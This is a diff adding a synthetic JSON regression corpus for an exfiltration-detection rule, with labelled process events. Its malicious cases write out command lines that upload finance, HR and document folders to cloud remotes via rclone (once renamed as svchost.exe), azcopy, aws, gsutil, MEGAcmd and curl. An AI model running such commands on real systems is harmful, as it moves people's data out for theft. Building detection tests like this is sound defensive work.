@@ -1,0 +1,263 @@
+{
+ "rule": "SX-015",
+ "description": "Synthetic labeled cases. A regression corpus, not a real-world evaluation.",
+ "cases": [
+  {
+   "id": "SX-015-m01",
+   "rule": "SX-015",
+   "label": "malicious",
+   "synthetic": true,
+   "note": "rclone copy to remote",
+   "events": [
+    {
+     "k": "p",
+     "img": "rclone.exe",
+     "par": "explorer.exe",
+     "cmd": "rclone.exe copy C:\\Finance mega:backup"
+    }
+   ]
+  },
+  {
+   "id": "SX-015-m02",
+   "rule": "SX-015",
+   "label": "malicious",
+   "synthetic": true,
+   "note": "rclone sync UNC to remote",
+   "events": [
+    {
+     "k": "p",
+     "img": "rclone.exe",
+     "par": "explorer.exe",
+     "cmd": "rclone.exe sync \\\\fs01\\hr remote:hr --transfers 16 -q"
+    }
+   ]
+  },
+  {
+   "id": "SX-015-m03",
+   "rule": "SX-015",
+   "label": "malicious",
+   "synthetic": true,
+   "note": "renamed rclone with flags",
+   "events": [
+    {
+     "k": "p",
+     "img": "C:\\ProgramData\\svchost.exe",
+     "par": "explorer.exe",
+     "cmd": "C:\\ProgramData\\svchost.exe copy D:\\data ftp1:out --no-check-certificate"
+    }
+   ]
+  },
+  {
+   "id": "SX-015-m04",
+   "rule": "SX-015",
+   "label": "malicious",
+   "synthetic": true,
+   "note": "renamed rclone, shape only",
+   "events": [
+    {
+     "k": "p",
+     "img": "C:\\Temp\\sync.exe",
+     "par": "explorer.exe",
+     "cmd": "C:\\Temp\\sync.exe copy \"C:\\Users\\a\\Documents\" cloud:docs"
+    }
+   ]
+  },
+  {
+   "id": "SX-015-m05",
+   "rule": "SX-015",
+   "label": "malicious",
+   "synthetic": true,
+   "note": "azcopy upload",
+   "events": [
+    {
+     "k": "p",
+     "img": "azcopy.exe",
+     "par": "explorer.exe",
+     "cmd": "azcopy.exe copy C:\\data https://acct.blob.core.windows.net/c?sv=1 --recursive"
+    }
+   ]
+  },
+  {
+   "id": "SX-015-m06",
+   "rule": "SX-015",
+   "label": "malicious",
+   "synthetic": true,
+   "note": "aws s3 upload",
+   "events": [
+    {
+     "k": "p",
+     "img": "aws.exe",
+     "par": "explorer.exe",
+     "cmd": "aws.exe s3 sync C:\\data s3://bucket/x"
+    }
+   ]
+  },
+  {
+   "id": "SX-015-m07",
+   "rule": "SX-015",
+   "label": "malicious",
+   "synthetic": true,
+   "note": "MEGAcmd upload",
+   "events": [
+    {
+     "k": "p",
+     "img": "mega-put.exe",
+     "par": "explorer.exe",
+     "cmd": "mega-put.exe C:\\data\\a.zip /in"
+    }
+   ]
+  },
+  {
+   "id": "SX-015-m08",
+   "rule": "SX-015",
+   "label": "malicious",
+   "synthetic": true,
+   "note": "gsutil upload",
+   "events": [
+    {
+     "k": "p",
+     "img": "gsutil.exe",
+     "par": "explorer.exe",
+     "cmd": "gsutil.exe -m cp -r C:\\data gs://bucket"
+    }
+   ]
+  },
+  {
+   "id": "SX-015-m09",
+   "rule": "SX-015",
+   "label": "malicious",
+   "synthetic": true,
+   "note": "rclone configured remote driven by a config file only",
+   "events": [
+    {
+     "k": "p",
+     "img": "C:\\Temp\\a.exe",
+     "par": "explorer.exe",
+     "cmd": "C:\\Temp\\a.exe --config C:\\Temp\\r.conf rcd"
+    }
+   ],
+   "known_gap": true
+  },
+  {
+   "id": "SX-015-m10",
+   "rule": "SX-015",
+   "label": "malicious",
+   "synthetic": true,
+   "note": "upload through a browser or HTTP client",
+   "events": [
+    {
+     "k": "p",
+     "img": "curl.exe",
+     "par": "explorer.exe",
+     "cmd": "curl.exe -F file=@C:\\data.zip https://example.com/up"
+    }
+   ],
+   "known_gap": true
+  },
+  {
+   "id": "SX-015-b01",
+   "rule": "SX-015",
+   "label": "benign",
+   "synthetic": true,
+   "note": "copy between drives",
+   "events": [
+    {
+     "k": "p",
+     "img": "cmd.exe",
+     "par": "explorer.exe",
+     "cmd": "cmd.exe /c copy C:\\a.txt D:\\backup\\a.txt"
+    }
+   ]
+  },
+  {
+   "id": "SX-015-b02",
+   "rule": "SX-015",
+   "label": "benign",
+   "synthetic": true,
+   "note": "robocopy to a share",
+   "events": [
+    {
+     "k": "p",
+     "img": "robocopy.exe",
+     "par": "explorer.exe",
+     "cmd": "robocopy.exe C:\\data \\\\fs01\\backup /mir"
+    }
+   ]
+  },
+  {
+   "id": "SX-015-b03",
+   "rule": "SX-015",
+   "label": "benign",
+   "synthetic": true,
+   "note": "print a file to a device",
+   "events": [
+    {
+     "k": "p",
+     "img": "cmd.exe",
+     "par": "explorer.exe",
+     "cmd": "cmd.exe /c copy C:\\a.txt LPT1:"
+    }
+   ]
+  },
+  {
+   "id": "SX-015-b04",
+   "rule": "SX-015",
+   "label": "benign",
+   "synthetic": true,
+   "note": "rclone version",
+   "events": [
+    {
+     "k": "p",
+     "img": "rclone.exe",
+     "par": "explorer.exe",
+     "cmd": "rclone.exe version"
+    }
+   ]
+  },
+  {
+   "id": "SX-015-b05",
+   "rule": "SX-015",
+   "label": "benign",
+   "synthetic": true,
+   "note": "aws s3 download",
+   "events": [
+    {
+     "k": "p",
+     "img": "aws.exe",
+     "par": "explorer.exe",
+     "cmd": "aws.exe s3 cp s3://bucket/x C:\\data\\x"
+    }
+   ]
+  },
+  {
+   "id": "SX-015-b06",
+   "rule": "SX-015",
+   "label": "benign",
+   "synthetic": true,
+   "note": "Copy-Item from the registry",
+   "events": [
+    {
+     "k": "p",
+     "img": "powershell.exe",
+     "par": "explorer.exe",
+     "cmd": "powershell.exe -c copy HKLM:\\SOFTWARE\\a C:\\a.reg"
+    }
+   ]
+  },
+  {
+   "id": "SX-015-b07",
+   "rule": "SX-015",
+   "label": "benign",
+   "synthetic": true,
+   "note": "git sync word only",
+   "events": [
+    {
+     "k": "p",
+     "img": "tool.exe",
+     "par": "explorer.exe",
+     "cmd": "tool.exe sync --url https://example.com/repo"
+    }
+   ]
+  }
+ ]
+}
